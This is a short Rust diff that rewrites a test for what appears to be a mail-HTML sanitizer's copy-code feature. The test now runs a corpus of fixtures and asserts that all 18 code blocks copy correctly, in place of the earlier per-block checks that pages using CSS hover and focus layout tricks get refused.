-        let mut i = 0;
-        for (name, trick, _) in &blocks {
-            let c = &codes[i];
-            i += 1;
-            if trick.is_empty() {
-                assert_eq!((c["text"].clone(), c["why"].clone()), ("cargo test".into(), "".into()), "{name}: {v}");
-            } else {
-                assert_eq!((c["text"].as_str(), c["why"].as_str()), (Some(""), Some("layout")), "{name} refuses: {v}");
-                assert!(c["trick"].as_str().is_some_and(|t| t.starts_with(trick)), "{name}: {trick} expected: {v}");
+        let (mut copied, mut total) = (0, 0);
+        let mut bad = Vec::new();
+        for (name, html) in fixtures {
+            let mail = super::sanitize_mail_html(html);
+            let v = edge_run(&mail, EACH);
+            for (i, c) in v["codes"].as_array().cloned().unwrap_or_default().iter().enumerate() {
+                total += 1;
+                let ok = c["ok"] == true && c["text"].as_str().is_some_and(|t| crate::code_preview::preview(t.to_string()).is_ok());
+                if ok { copied += 1; } else { bad.push(format!("{name}#{i}: {c}")); }
+                eprintln!("CORPUS {name}#{i}: {}", if ok { "copies" } else { "no working button" });
             }
         }
-        // a :focus rule on the page, however harmless it looks, refuses the blocks it matches
-        let v = edge_run("<html><head><style>pre:focus{outline:none}</style></head><body><pre><code>echo ok</code></pre></body></html>",
-            "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
-        assert_eq!((v["codes"][0]["why"].clone(), v["codes"][0]["trick"].clone()), ("layout".into(), "hover".into()), "{v}");
+        eprintln!("CORPUS copied {copied} of {total} blocks");
+        assert_eq!(total, 18, "the corpus has 18 blocks");
+        assert!(bad.is_empty(), "{bad:#?}");
     }
 
     #[test]
